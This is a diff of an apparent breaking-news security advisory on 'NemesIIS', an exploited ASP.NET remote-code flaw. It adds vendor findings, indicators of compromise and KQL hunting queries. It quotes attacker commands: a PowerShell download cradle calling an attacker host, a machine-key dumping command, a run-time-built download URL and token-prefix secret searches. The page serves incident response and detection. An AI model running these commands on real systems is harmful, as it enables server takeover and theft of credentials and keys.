@@ -18,7 +18,7 @@
 <meta property="og:image:height" content="630">
 <meta property="og:image:alt" content="A red BREAKING banner over the headline: NemesIIS, a one-request takeover of IIS servers, is being exploited.">
 <meta property="article:published_time" content="2026-12-09T12:46:00-07:00">
-<meta property="article:modified_time" content="2026-12-10T10:40:00-07:00">
+<meta property="article:modified_time" content="2026-12-10T17:36:00-07:00">
 <meta name="twitter:card" content="summary_large_image">
 <link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'%3E%3Crect width='32' height='32' fill='%2307060f'/%3E%3Cpath d='M16 4 29 27H3z' fill='none' stroke='%23ff3b5c' stroke-width='2.5'/%3E%3Cpath d='M16 12v8M16 23v1' stroke='%23ff3b5c' stroke-width='2.5'/%3E%3C/svg%3E">
 <link rel="preload" href="../../../shared/fonts/chakra-petch-latin-700.woff2" as="font" type="font/woff2" crossorigin>
@@ -34,7 +34,7 @@
     <h1 class="article-title">NemesIIS: Windows web servers running ASP.NET are being taken over with one request</h1>
     <div class="status-banner" data-status="BREAKING">
       <span class="bn-chip" data-status="BREAKING">BREAKING</span>
-      <p>This story is breaking. <span class="bn-detail">Last updated <time datetime="2026-12-09T14:58:00-07:00">9 Dec 2026, 14:58 MST</time> · first published <time datetime="2026-12-09T12:46:00-07:00">9 Dec 2026, 12:46 MST</time> · <a href="#updates">update log</a></span></p>
+      <p>This story is breaking. <span class="bn-detail">Last updated <time datetime="2026-12-10T17:36:00-07:00">10 Dec 2026, 17:36 MST</time> · first published <time datetime="2026-12-09T12:46:00-07:00">9 Dec 2026, 12:46 MST</time> · <a href="#updates">update log</a></span></p>
     </div>
     <p class="lede">A flaw in classic ASP.NET, the web framework built into Windows, lets anyone on the internet run code on a server with a single web request: no password, no click, and no special setup, because a fresh install with the default website is enough. Microsoft fixed it on Tuesday, 8 December. By Wednesday morning attackers were using it, and one security company alone had counted more than 1,500 servers hit; by the afternoon, attackers were trying to deploy ransomware. If you run IIS, including Exchange, WSUS, Remote Desktop Web Access or your own .NET sites, <b>install the December .NET Framework update and restart today</b>. The Windows update on its own doesn't fix it. Then check whether you were hit: this page has the patches, the signs to look for, and queries for the tools you already have.</p>
   </div>
@@ -270,26 +270,36 @@ W3CIISLog
       <li>The ransomware lands as <code>C:\Windows\System32\svchost.</code> plus five random characters, <code>.exe</code>. "The real service host has no such name."</li>
     </ul>
     <p>It also saw a dropper disguised as a picture, saved as <code>C:\Users\Public\nvm.exe</code>, and a self-deleting <code>C:\ProgramData\b.bat</code>. One detail suggests an existing criminal operation that added NemesIIS to its kit: "The toolkit is older than this vulnerability. The same loader was seen on SQL Servers without IIS from late November". So a <code>sqlps.exe</code> hit that doesn't involve the IIS worker may be something else, and still worth chasing. Bitdefender publishes <a href="https://github.com/bitdefender/malware-ioc/blob/master/2026_12-nemesiis-iocs.csv">its full indicator list</a> and osquery queries for its own customers' Live Search.</p>
+    <p>Its 10 December update adds what came next. Secrets: besides the environment-variable dump described <a href="#firsthand">below</a>, "Others compress and encode whole application settings files, including appsettings.Development.json, and the DefaultAppPool.config file, and sweep every site folder listed in applicationHost.config plus Plesk and MailEnable configuration and backups." A backdoor account: GodPotato, loaded in memory, "creates a local account named svc_iis followed by six hexadecimal characters and adds it to the Administrators and Remote Desktop Users groups", the same name Arctic Wolf reports. And the first lateral movement anyone has reported: "In one case, connection strings taken from the IIS server were used to open internal SQL Servers, turn on xp_cmdshell (the feature that lets SQL Server run operating-system commands) and run commands." New stager and download servers sit outside the earlier range, and Bitdefender warns that "Indicators now differ from one customer to the next, so our SOC hunts on behavior and does not rely only on the IOC list." Run the behaviour queries below, not just the address lists.</p>
     <h3 id="rapid7">Rapid7: stealing the machine key to get back in after a patch</h3>
     <p>Rapid7 saw the same Cobalt Strike stager, <code>IEX ((new-object net.webclient).downloadstring('hxxp://38.33.137[.]165:30858/Wmdrb'))</code>, and published the beacon's settings: version 4.4, port 21053, and a user agent from Firefox 3.6 on Windows XP. More important for everyone who has already patched: "Rapid7 observed the threat actors target machine keys on the impacted servers to establish persistence after a patch." The command searched .NET's config files for <code>machineKey</code> and dumped the registry key where ASP.NET keeps the keys it generates itself:</p>
     <pre class="code"><code>cmd.exe /c (echo NEMESIIStzfn900&amp;findstr /s /i /c:machineKey C:\WINDOWS\Microsoft.NET\Framework64\v4.0.30319\Config\*.config&amp;echo NEMESIIStzfn901&amp;findstr /s /i /c:machineKey C:\WINDOWS\Microsoft.NET\Framework\v4.0.30319\Config\*.config&amp;echo NEMESIIStzfn902&amp;whoami /user&amp;echo NEMESIIStzfn903&amp;reg query HKLM\SOFTWARE\Microsoft\ASP.NET\4.0.30319.0\AutoGenKeys /s) &gt; C:\WINDOWS\TEMP\o_yvsho6.txt 2&gt;&amp;1</code></pre>
     <p>The output file held "the full AutoGenKeyV4 Machine key". With the machine key, an attacker can forge ViewState, and that runs code on the server whether or not NemesIIS is patched. If a server was exploited, <a href="#compromised">regenerate its machine key</a>, including the auto-generated one. Rapid7 also lists 16 source addresses it saw attacking; we haven't copied them, because scanning addresses change constantly, but they're <a href="https://www.rapid7.com/blog/post/etr-nemesiis-cve-2026-142748-critical-unauthenticated-remote-code-execution-in-microsoft-net-framework/#indicators-of-compromise">in Rapid7's post</a>.</p>
+    <h3 id="arcticwolf">Arctic Wolf: 34,794 attempts, and the compiler footprint</h3>
+    <p>Arctic Wolf saw its first exploit attempt at about 07:20 UTC on 9 December: "Arctic Wolf identified 34,794 HTTP events, representing 124 payload families." Most only test whether code runs, by setting a response header such as <code>X-Marker: hackedhacked</code> or sending back <code>whoami</code> output; others take commands through an <code>X-Cmd</code> header, a request parameter or the User-Agent. It has confirmed compromises: "Observed payloads included remote access tooling and cryptocurrency miners." It adds three things:</p>
+    <ul class="rules">
+      <li><b>The compiler footprint.</b> "In compromised IIS environments, w3wp.exe initiated ASP.NET compilation of VB.NET payloads using vbc.exe and cvtres.exe", and the worker writes the generated source as <code>App_Web_*.vb</code>. Every working exploit compiles, whatever its payload does, so this catches variants nobody has listed yet. Sites written in VB.NET compile the same way, so baseline first.</li>
+      <li><b>Machine keys read straight from memory.</b> One payload reads ASP.NET's auto-generated keys by reflection, <code>GetType(HttpRuntime).GetField("s_autogenKeys",40)</code>, and writes them into the response. That never touches the registry or a config file, so no command-line or file search catches it. Arctic Wolf is careful: "The HTTP payload dataset establishes extraction attempts, not successful disclosure of usable keys." We'd still <a href="#compromised">regenerate the keys</a> of any server that was exploited.</li>
+      <li><b>Web shells and a backdoor account.</b> Attempts to write <code>ant.aspx</code> (a shell for the AntSword web shell manager), <code>resp1a2b3.aspx</code> and <code>nms_k7p.aspx</code>, and a reported local account named <code>svc_iis</code> followed by more characters. "Available HTTP telemetry does not establish successful machine key extraction or web-shell deployment."</li>
+    </ul>
+    <p>It also saw data sent out through two legitimate services, <code>webhook.site</code> and <code>ntfy.sh</code>. Don't block them across the board, but an IIS worker, or a shell it started, has no reason to call them. Arctic Wolf lists one more server whose role it hasn't established, and two addresses that sent exploit requests; as with Rapid7, we haven't copied those, and they're <a href="https://arcticwolf.com/resources/blog/nemesiis-cve-2026-142748-unauthenticated-remote-code-execution-in-asp-net-on-net-framework-exploited/">in its post</a>.</p>
     <h3 id="firsthand">Seen first-hand: going after API keys</h3>
     <aside class="callout" data-kind="verified">
       <p class="callout-label">First-hand: seen by the author on affected servers</p>
       <p>We've seen this on exploited servers ourselves. We won't say whose or where; we can say it happened.</p>
     </aside>
-    <p>After getting in, attackers hunted for secrets in three ways that go beyond the published reports:</p>
+    <p>After getting in, attackers hunted for secrets in three ways. Others report overlapping activity, noted under each:</p>
     <ul class="rules">
-      <li><b>Environment variables, printed in full.</b> Anything set machine-wide or for an application pool, such as cloud and AI provider keys, is visible to code running in the IIS worker. Treat every secret in an environment variable on an exploited server as stolen.</li>
-      <li><b>API tokens in config files.</b> A <code>findstr /m</code> search of <code>C:\inetpub</code>'s <code>.config</code> and <code>.json</code> files for token prefixes: <code>AKIA</code> (AWS access key IDs), <code>sk-ant-</code> (Anthropic), <code>sk-proj-</code> (OpenAI), <code>AIza</code> (Google), <code>hf_</code> (Hugging Face), <code>ghp_</code> (GitHub) and <code>xoxb-</code> (Slack bots). <code>/m</code> prints only the names of matching files, but whoever can run it can read those files next.</li>
-      <li><b>AWS credential files</b> in user profiles (<code>C:\Users\*\.aws\credentials</code>).</li>
+      <li><b>Environment variables, printed in full.</b> Anything set machine-wide or for an application pool, such as cloud and AI provider keys, is visible to code running in the IIS worker. Treat every secret in an environment variable on an exploited server as stolen. Bitdefender has since seen the same on its customers' servers: "One script dumps environment variables whose names match AI services and generic secret patterns (such as OPENAI, ANTHROPIC, AZURE_OPENAI, API_KEY, SECRET and TOKEN), and then searches C:\inetpub, C:\websites and C:\ProgramData." Kaseya also mentions attackers searching environment variables for API keys.</li>
+      <li><b>API tokens in config files.</b> A <code>findstr /m</code> search of <code>C:\inetpub</code>'s <code>.config</code> and <code>.json</code> files for token prefixes: <code>AKIA</code> (AWS access key IDs), <code>sk-ant-</code> (Anthropic), <code>sk-proj-</code> (OpenAI), <code>AIza</code> (Google), <code>hf_</code> (Hugging Face), <code>ghp_</code> (GitHub) and <code>xoxb-</code> (Slack bots). <code>/m</code> prints only the names of matching files, but whoever can run it can read those files next. Field Effect and Huntress report similar <code>findstr /si /i /m</code> sweeps of the web root, for keywords such as <code>api_key</code>, <code>apikey</code>, <code>token</code> and <code>AWS_ACCESS_KEY_ID</code>. A search for the providers' own key prefixes, as here, isn't in any report we've read.</li>
+      <li><b>AWS credential files</b> in user profiles (<code>C:\Users\*\.aws\credentials</code>). No report we've read mentions this file; Huntress and Field Effect describe a sweep of the cloud metadata services instead.</li>
     </ul>
     <p>Huntress saw a similar search for connection strings, AWS keys and machine keys, and later a sweep for cloud credentials, including the tokens a cloud VM's metadata service hands out. Together they say the same thing: attackers want the keys that reach beyond the server, so rotate them. <a href="NemesIIS_LeakScope.ps1" download>NemesIIS_LeakScope.ps1</a> repeats all of these searches on a server and lists what it finds, without showing the values.</p>
     <h3>Others</h3>
     <ul class="rules">
       <li><span class="kind" data-kind="verified">read</span> <b>CISA</b> added CVE-2026-142748 to the KEV catalog on 9 December, due 12 December, with forensic triage required. <b>Microsoft</b> now marks it "Exploited: Yes": revision 2.1 says "As of 12/9/2026, Microsoft had reliable evidence of observed attacks against exploitation of this vulnerability" (checked in Microsoft's update API on 10 December).</li>
       <li><span class="kind" data-kind="verified">read</span> The <b>UK's NCSC</b> is "aware of active exploitation" and suggests isolating affected systems and replacing them "with a new, fully up-to-date system". <b>Canada's Cyber Centre</b> (AL26-030) adds "Rotate ASP.NET machine keys and restart the service." NHS England (CC-4911) and Turkey's national CERT (TR-26-1727) have also issued alerts; we couldn't open them.</li>
+      <li><span class="kind" data-kind="verified">read</span> <b>Kaseya</b> saw it first at 09:22 UTC on 9 December and, "Within the first day we saw it on more than 200 servers protected by Datto EDR". It lists two more web shell names, <code>health.aspx</code> and <code>svc_</code> plus six characters, staging files in <code>C:\Users\Public</code>, and a download address assembled at run time to dodge searches (all in the <a href="#iocs">indicator table</a>).</li>
       <li><span class="kind" data-kind="verified">read</span> <b>VulnCheck</b>'s canaries "began detecting exploitation" shortly after 9 a.m. Eastern on 9 December. <b>watchTowr</b>'s honeypots captured in-the-wild exploitation the same day.</li>
       <li><span class="kind" data-kind="reported">reported</span> <b>GreyNoise</b> recorded nearly 220 events, the earliest at 23:24 UTC on 8 December, mostly from IP addresses in France, BleepingComputer reports; Searchlight cites the same time. <b>Previdian</b> counted "a little more than 1,900 attempts from 50 unique attacker IP addresses", and <b>Blackpoint</b> saw a Windows variant of the TDGate remote access trojan delivered, both via BleepingComputer.</li>
       <li><span class="kind" data-kind="verified">read</span> Many attempts fail. Kevin Beaumont: "most of the spray and pray people doing NemesIIS don’t yet understand that x86 folder paths don’t work on AMD64 so their payloads don’t work". He adds that it's "easy to do" right. Don't count on attackers staying confused.</li>
@@ -375,7 +385,34 @@ W3CIISLog
           <tr><td>IIS log</td><td>GETs for <code>o_[6 characters].txt</code>; exploit requests with no User-Agent; padding-only paths of 250 to 298 characters; bursts of the same payload with different WinSxS folder names, 404 then 200</td><td>Read-back, scanning and guessing</td><td>Huntress</td></tr>
           <tr><td>IIS log</td><td>Encoded full-width quote <code>%EF%BC%82</code>, paragraph separator <code>%E2%80%A9</code>, and a cookieless token such as <code>/(X(A))/</code></td><td>Other shapes of the same request</td><td>Bitdefender, CERT-EU</td></tr>
           <tr><td>IIS log</td><td>404 for an 8.3 short name such as <code>WEB~1.CON</code>, then 206 responses to the same client</td><td>A possible <a href="#iis2bleed">iis2bleed</a> attempt. Short-name 404s alone are common from scanners</td><td>CERT-EU</td></tr>
-          <tr><td>Response</td><td><code>X-Marker: hackedhacked</code></td><td>The header Searchlight's public proof of concept sets; Huntress saw "its harmless response header" in one incident</td><td>Searchlight, Huntress</td></tr>
+          <tr><td>Response</td><td><code>X-Marker: hackedhacked</code></td><td>The header Searchlight's public proof of concept sets; Huntress saw "its harmless response header" in one incident</td><td>Searchlight, Huntress, Arctic Wolf</td></tr>
+          <tr><td>Network</td><td><code>134.255.225[.]217:8082/get/9BA1ySBQj8/sb.bat</code></td><td>Batch file from a staging server already listed above</td><td>Arctic Wolf</td></tr>
+          <tr><td>Network</td><td><code>webhook[.]site</code>, <code>ntfy[.]sh</code>, called by <code>w3wp.exe</code> or a shell it started</td><td>Legitimate services used to send data out. Check, don't block outright</td><td>Arctic Wolf</td></tr>
+          <tr><td>File</td><td><code>C:\ProgramData\pwsh.exe</code></td><td>A copy of PowerShell in an odd place</td><td>Arctic Wolf</td></tr>
+          <tr><td>File</td><td><code>C:\Windows\Temp\.X83d322-u</code></td><td>Appears after the fake <code>svchost.exe</code> runs</td><td>Arctic Wolf</td></tr>
+          <tr><td>File</td><td><code>%TEMP%\mjPPoTab\svchost.exe</code>, <code>%TEMP%\wiLpaAn7\svchost.exe</code></td><td>Download-and-run targets</td><td>Arctic Wolf</td></tr>
+          <tr><td>File</td><td><code>C:\inetpub\wwwroot\r399db.txt</code>; <code>n1407d89c.txt</code>, <code>%TEMP%\o</code>, <code>%TEMP%\e</code></td><td>Database and application discovery output; command output read back over HTTP</td><td>Arctic Wolf</td></tr>
+          <tr><td>File</td><td><code>ant.aspx</code> (in <code>C:\inetpub\wwwroot</code>), <code>resp1a2b3.aspx</code>, <code>nms_k7p.aspx</code></td><td>Web shells; <code>ant.aspx</code> works with AntSword. Write attempts: success not established</td><td>Arctic Wolf</td></tr>
+          <tr><td>File</td><td><code>App_Web_*.vb</code> written by <code>w3wp.exe</code>, with <code>vbc.exe</code> and <code>cvtres.exe</code> starting</td><td>The exploit's code being compiled. Sites written in VB.NET do this too</td><td>Arctic Wolf</td></tr>
+          <tr><td>Account</td><td>Local accounts named <code>svc_iis</code> plus six hex characters, in Administrators and Remote Desktop Users</td><td>Backdoor account, created by GodPotato loaded in memory</td><td>Arctic Wolf, Bitdefender</td></tr>
+          <tr><td>Response</td><td>Headers <code>X-NemesIIS</code>, <code>X-VulTriggered</code>, <code>X-Proof</code>, <code>X-Whoami</code>, <code>X-Out</code>, <code>X-P</code>, <code>X-Rid</code>; request header <code>X-Cmd</code></td><td>Exploit checks and a command channel. IIS logs don't record headers; a WAF, proxy or sensor that sees decrypted traffic can</td><td>Arctic Wolf</td></tr>
+          <tr><td>Response</td><td><code>NEMESIISr1vuo00</code>, <code>NEMESIISr1vuo01</code></td><td>Markers around command output</td><td>Arctic Wolf</td></tr>
+          <tr><td>IIS log</td><td><code>nemesiis-probe.aspx</code>, <code>NonexistantProbe.aspx.js</code>, <code>Probe.ashx</code>, <code>iisstart.htm.js</code></td><td>Probe paths in exploit requests, not necessarily files</td><td>Arctic Wolf</td></tr>
+          <tr><td>Network</td><td><code>130.94.109[.]54</code>, <code>149.104.83[.]63</code> (<code>x.ps1</code>)</td><td>Stager hosts outside the 38.33.137.0/24 range; the script is saved as <code>C:\Windows\Temp\b.dat</code></td><td>Bitdefender</td></tr>
+          <tr><td>Network</td><td><code>154.66.106[.]155:8080</code> (<code>msedge.exe</code>)</td><td>Saved as <code>C:\Windows\Temp\svchost.exe</code></td><td>Bitdefender</td></tr>
+          <tr><td>Network</td><td><code>130.12.182[.]25:8080</code> (<code>winhost.exe</code>)</td><td>Saved as <code>C:\ProgramData\WinHost\winhost.exe</code></td><td>Bitdefender</td></tr>
+          <tr><td>Network</td><td><code>91.92.43[.]233:9091</code> (<code>svchost.exe</code>)</td><td>Implant saved as <code>C:\Users\Public\updater.exe</code> or <code>client.exe</code>, after a command line that starts <code>echo HG</code> and eight hex characters</td><td>Bitdefender</td></tr>
+          <tr><td>Network</td><td><code>hxxp://104.223.123[.]137:30004/file.exe</code>; SHA-256 <code>bfb26c32a47b6ddd438b9073067353a3b7dc8083402e7cb5b2330ff89fde023d</code></td><td>Shellcode loader the IIS worker downloads with <code>curl</code> after a connectivity test</td><td>Bitdefender</td></tr>
+          <tr><td>Network</td><td><code>180.71.194[.]241</code> port <code>8889</code> (path <code>/s</code>)</td><td>The miner server already listed, on a third port</td><td>Kaseya</td></tr>
+          <tr><td>File</td><td><code>%TEMP%\cve.exe_N.b64</code> pieces, rebuilt into <code>cve.exe</code></td><td>An executable smuggled in as many small Base64 pieces, to get around upload limits and file scanning</td><td>Bitdefender</td></tr>
+          <tr><td>File</td><td><code>C:\inetpub\wwwroot\health.aspx</code>, <code>C:\inetpub\wwwroot\svc_</code> plus six characters <code>.aspx</code></td><td>Web shells. A real health-check page can be called <code>health.aspx</code>: read it</td><td>Kaseya</td></tr>
+          <tr><td>File</td><td><code>C:\Users\Public\ws.b64</code>, <code>C:\Users\Public\pot.ps1</code></td><td>Web shell staging</td><td>Kaseya</td></tr>
+          <tr><td>Command</td><td><code>echo M</code> plus ten digits and <code>k</code>; <code>MARKEROK</code> after a check against <code>msftconnecttest.com</code></td><td>Markers from the newer stagers</td><td>Bitdefender</td></tr>
+          <tr><td>Command</td><td><code>NEMESIIS</code> plus five characters and two digits (for example <code>NEMESIISr1vuo00</code>)</td><td>Markers echoed between commands</td><td>Kaseya, Arctic Wolf, Rapid7</td></tr>
+          <tr><td>Command</td><td><code>'http:{0}{0}149.104.111.71{0}x'-f[char]47</code></td><td>A download address built at run time, so a plain search for the URL misses it</td><td>Kaseya</td></tr>
+          <tr><td>Command</td><td><code>mshta.exe</code> fetching a remote HTA file</td><td>Ahead of the security-tool killer</td><td>Bitdefender</td></tr>
+          <tr><td>Command</td><td>Commands that compress and Base64-encode <code>appsettings*.json</code> or <code>DefaultAppPool.config</code></td><td>Settings files taken whole, secrets and all</td><td>Bitdefender</td></tr>
+          <tr><td>SQL Server</td><td><code>xp_cmdshell</code> turned on by an application account (Application log, event 15457), then commands run by <code>sqlservr.exe</code></td><td>Lateral movement with connection strings taken from the IIS server</td><td>Bitdefender</td></tr>
         </tbody>
       </table>
     </div>
@@ -398,7 +435,7 @@ W3CIISLog
     or (InitiatingProcessParentFileName =~ "w3wp.exe" and InitiatingProcessFileName in~ ("cmd.exe", "powershell.exe"))
 | where FileName in~ ("cmd.exe", "powershell.exe", "pwsh.exe", "whoami.exe", "hostname.exe", "ipconfig.exe",
     "tasklist.exe", "netstat.exe", "net.exe", "net1.exe", "route.exe", "certutil.exe", "findstr.exe", "systeminfo.exe",
-    "sqlps.exe", "reg.exe", "netsh.exe", "curl.exe", "schtasks.exe", "type.exe", "systeminfo.exe", "arp.exe")
+    "sqlps.exe", "reg.exe", "netsh.exe", "curl.exe", "schtasks.exe", "type.exe", "systeminfo.exe", "arp.exe", "mshta.exe")
 | extend Match = case(
     ProcessCommandLine has_any ("ENDNMSS", "NEMESIIS-END", "NEMESIIS-CMD", "__NEMESIIS_DONE__")
         or ProcessCommandLine matches regex @"@@[0-9a-fA-F]{10}:\d+:[BE]@@", "Field Effect, Sophos: NemesIIS tooling markers",
@@ -415,6 +452,11 @@ W3CIISLog
     ProcessCommandLine contains "Invoke-ConPtyShell", "Huntress: interactive reverse shell",
     ProcessCommandLine matches regex @"(?i)\\Temp\\KB\d+\.tmp", "Huntress: output file dressed up as an update",
     ProcessCommandLine contains "169.254.169.254", "Huntress: cloud metadata request",
+    ProcessCommandLine matches regex @"(?i)NEMESIISr1vuo|webhook\.site|ntfy\.sh|\\(mjPPoTab|wiLpaAn7)\\|r399db\.txt|n1407d89c\.txt|/sb\.bat", "Arctic Wolf: markers, drops or data sent out",
+    ProcessCommandLine matches regex @"(?i)\bnet1?(\.exe)?\s+user\s+svc_iis\S*\s.*/add", "Arctic Wolf, Bitdefender: backdoor account",
+    ProcessCommandLine matches regex @"(?i)MARKEROK|msftconnecttest\.com|echo M\d{10}k|cve\.exe_\d+\.b64|\\WinHost\\winhost\.exe|\\Users\\Public\\(updater\.exe|client\.exe|ws\.b64|pot\.ps1)|\\Temp\\b\.dat|\{0\}\{0\}[\d.]+\{0\}.*\[char\]47", "Bitdefender, Kaseya: newer stagers, markers and drops",
+    ProcessCommandLine matches regex @"(?i)appsettings[^\s\\/""]*\.json|DefaultAppPool\.config|MailEnable", "Bitdefender: settings file theft",
+    FileName =~ "mshta.exe", "Bitdefender: mshta fetching a remote HTA",
     ProcessCommandLine contains "NEMESIIS-RCE", "Huntress: one-request check",
     ProcessCommandLine matches regex @"(?i)\\TEMP\\o_[a-z0-9]{6}\.txt", "Huntress: run-and-read-back loader",
     ProcessCommandLine matches regex @"set /a \d{8}-1", "Huntress, Field Effect: arithmetic check",
@@ -442,25 +484,37 @@ W3CIISLog
     or FolderPath matches regex @"(?i)\\Temp\\W\d+\\zoom\.exe$"
     or FolderPath in~ (@"C:\ProgramData\winsvc.exe", @"C:\Users\Public\AGHelper_x64.exe")
     or FileName in~ ("netsvc.exe", "iis2.exe")
+    or FolderPath =~ @"C:\ProgramData\pwsh.exe"
+    or FolderPath in~ (@"C:\ProgramData\WinHost\winhost.exe", @"C:\Users\Public\updater.exe", @"C:\Users\Public\client.exe")
+    or FileName =~ "cve.exe"
+    or ProcessCommandLine matches regex @"(?i)\bnet1?(\.exe)?\s+user\s+svc_iis"
 | extend ViaIIS = InitiatingProcessFileName =~ "w3wp.exe" or InitiatingProcessParentFileName =~ "w3wp.exe"
 | project Timestamp, DeviceName, AccountName, FileName, ProcessCommandLine,
     InitiatingProcessFileName, InitiatingProcessParentFileName, ViaIIS
 | order by Timestamp asc</code></pre>
-    <p>The compiler footprint. A VB.NET site compiling its own pages does this too, so look for servers that don't usually compile VB, and for bursts:</p>
-    <pre class="code"><code>DeviceProcessEvents
-| where Timestamp &gt; datetime(2026-12-01)
-| where InitiatingProcessFileName =~ "w3wp.exe" and FileName =~ "vbc.exe"
-| summarize Compiles = count(), First = min(Timestamp), Last = max(Timestamp) by DeviceName, Day = bin(Timestamp, 1d)
-| order by Day asc, Compiles desc</code></pre>
+    <p>The compiler footprint (Huntress, Arctic Wolf): the worker starting <code>vbc.exe</code>, <code>cvtres.exe</code> under it, and the worker writing <code>App_Web_*.vb</code> source. A VB.NET site compiling its own pages does this too, so look for servers that don't usually compile VB, and for bursts:</p>
+    <pre class="code"><code>union
+    (DeviceProcessEvents
+    | where Timestamp &gt; datetime(2026-12-01)
+    | where (InitiatingProcessFileName =~ "w3wp.exe" and FileName =~ "vbc.exe")
+        or (InitiatingProcessParentFileName =~ "w3wp.exe" and FileName =~ "cvtres.exe")
+    | project Timestamp, DeviceName, Kind = tolower(FileName)),
+    (DeviceFileEvents
+    | where Timestamp &gt; datetime(2026-12-01)
+    | where InitiatingProcessFileName =~ "w3wp.exe" and FileName matches regex @"(?i)^App_Web_.*\.vb$"
+    | project Timestamp, DeviceName, Kind = "App_Web_*.vb")
+| summarize Events = count(), First = min(Timestamp), Last = max(Timestamp) by DeviceName, Kind, Day = bin(Timestamp, 1d)
+| order by Day asc, Events desc</code></pre>
     <p>Files and network indicators: payload and command servers from every report, web shell and persistence file names, Field Effect's and Huntress's hashes, the processes the Cobalt Strike beacon hides in, and requests to the cloud metadata service (<code>169.254.169.254</code>). Sites that use managed identities make those requests by design, so check which pools normally do:</p>
     <pre class="code"><code>let iocIps = dynamic(["149.104.111.71", "212.83.162.37", "38.33.129.162", "38.33.135.99", "129.226.91.205", "38.102.85.181", "45.39.198.18",
-    "179.43.175.22", "45.248.9.172", "45.86.68.64", "134.255.225.217", "38.242.137.130", "180.71.194.241", "59.96.60.100", "104.243.43.115", "149.56.17.168", "132.243.175.158"]);
+    "179.43.175.22", "45.248.9.172", "45.86.68.64", "134.255.225.217", "38.242.137.130", "180.71.194.241", "59.96.60.100", "104.243.43.115", "149.56.17.168", "132.243.175.158",
+    "130.94.109.54", "149.104.83.63", "154.66.106.155", "130.12.182.25", "91.92.43.233", "104.223.123.137"]);
 let iocHosts = dynamic(["kaquanhao.oss-cn-hongkong.aliyuncs.com", "45-39-198-18.sslip.io",
     "179.43.175.22.nip.io", "888317.xyz", "f1push-eino.workers.dev", "pub-9156483da38d45109355f96a7ae12cc1.r2.dev"]);
 // Files on disk only: the stager script (Wmdrb) runs in memory, so its hash never shows up in file events
 let iocHashes = dynamic(["0c1abd84493b0f6b8599c643fdfa448c3f48b50035f2df16e09f4d1f803e39b7", "56813d5b3e613d332cb471b1a777c111a87cb16bfa568a23b639f7bc16b17666",
     "f004643fe2538eae4051661e0a567498d46c81c934bf0e0a8ea2ed454e39cc41", "848b00a1917641c94c516f7df6f76cd15430067227fdcb8dbefb75645c8f2259", "64e12790ce9c2034a88f5ab07bbce5ff7f44a0709e06b908a52df239b0ab8cdb", "a976f0d51770b827dc18a34203d5553d09c95834183e8a614b648ce5f8963e01",
-    "0d3f761873a729132988c52770e8aa379724e582bf37fc917c07e05bed1a7fa3", "1a7e72ba208a6bf250530ff5b7796fda7aa23fb7db9ddcde0f894675b48529c0", "1e2d3265e4b6eb47f79a5b0aa7c81e809aece78f302b328054dce44be4e11e96", "29034afdc04c9ba19b0c14c4f62ac3adecebd161366f4dcb511f170b47bc4faa", "30f1d6969e87afd2412be26dcd1bf2327345a76f718c40bddd5691f6123d28a2", "3759c83512fb5e5012177285393a5ddcc3b221ca426373da997d5dd7dc029adb", "5ca0e85ccae777ee3e0ffcf3588bc7fe03229753f4e9e49331426ef7a28c1257", "7ae476e5512cfc5a1b8e43047ffd4e9d04b0e5d4ba80db5e1c0f3c99f655ebfe", "904f2ba6d5a4d7d1987170f87d21b6d8c2cb32dc17bb2a3576e168ea2fd6dbb9", "90a17fd47fe1042cd86ae32fba8d9a5ccdef6162578d9c384fe534112700fb64", "92e0ef107b8f1091b57d552075417d246cb2ece5abef48c85da58d63c4bb7bbd", "99d8cac47b4375cc521d625fdbb3ef80dd735fb0b698c79b5d43dac1fb974820", "9a8e9d587b570d4074f1c8317b163aa8d0c566efd88f294d9d85bc7776352a28", "9b37d451a5ff56a337a5398713326e98b07f70c672e3a1fd642dfc68a016d97b", "a07b4c8cb8c9703ea2a93e02f8e37c18b2c1ded8a01c35061abc8aafd6749636", "a50d9954c0a50e5804065a8165b18571048160200249766bfa2f75d03c8cb6d0"]);
+    "0d3f761873a729132988c52770e8aa379724e582bf37fc917c07e05bed1a7fa3", "1a7e72ba208a6bf250530ff5b7796fda7aa23fb7db9ddcde0f894675b48529c0", "1e2d3265e4b6eb47f79a5b0aa7c81e809aece78f302b328054dce44be4e11e96", "29034afdc04c9ba19b0c14c4f62ac3adecebd161366f4dcb511f170b47bc4faa", "30f1d6969e87afd2412be26dcd1bf2327345a76f718c40bddd5691f6123d28a2", "3759c83512fb5e5012177285393a5ddcc3b221ca426373da997d5dd7dc029adb", "5ca0e85ccae777ee3e0ffcf3588bc7fe03229753f4e9e49331426ef7a28c1257", "7ae476e5512cfc5a1b8e43047ffd4e9d04b0e5d4ba80db5e1c0f3c99f655ebfe", "904f2ba6d5a4d7d1987170f87d21b6d8c2cb32dc17bb2a3576e168ea2fd6dbb9", "90a17fd47fe1042cd86ae32fba8d9a5ccdef6162578d9c384fe534112700fb64", "92e0ef107b8f1091b57d552075417d246cb2ece5abef48c85da58d63c4bb7bbd", "99d8cac47b4375cc521d625fdbb3ef80dd735fb0b698c79b5d43dac1fb974820", "9a8e9d587b570d4074f1c8317b163aa8d0c566efd88f294d9d85bc7776352a28", "9b37d451a5ff56a337a5398713326e98b07f70c672e3a1fd642dfc68a016d97b", "a07b4c8cb8c9703ea2a93e02f8e37c18b2c1ded8a01c35061abc8aafd6749636", "a50d9954c0a50e5804065a8165b18571048160200249766bfa2f75d03c8cb6d0", "bfb26c32a47b6ddd438b9073067353a3b7dc8083402e7cb5b2330ff89fde023d"]);
 union
     (DeviceFileEvents
     | where Timestamp &gt; datetime(2026-11-25)
@@ -478,6 +532,13 @@ union
             "iis2.exe", "avkiller_2d.zip", "v8agent.exe")
         or FileName matches regex @"(?i)^([0-9a-f]{8}_svc\.cmd|nmx_[0-9a-f]{8}\.txt)$"
         or FolderPath contains @"\EdgeComponentStaging\"
+        or FolderPath in~ (@"C:\ProgramData\pwsh.exe", @"C:\Windows\Temp\.X83d322-u", @"C:\inetpub\wwwroot\r399db.txt")
+        or FolderPath matches regex @"(?i)\\(mjPPoTab|wiLpaAn7)\\svchost\.exe$"
+        or FileName in~ ("ant.aspx", "resp1a2b3.aspx", "nms_k7p.aspx", "n1407d89c.txt")
+        or FolderPath in~ (@"C:\Windows\Temp\b.dat", @"C:\ProgramData\WinHost\winhost.exe", @"C:\Users\Public\updater.exe",
+            @"C:\Users\Public\client.exe", @"C:\Users\Public\ws.b64", @"C:\Users\Public\pot.ps1")
+        or FileName matches regex @"(?i)^cve\.exe_\d+\.b64$"
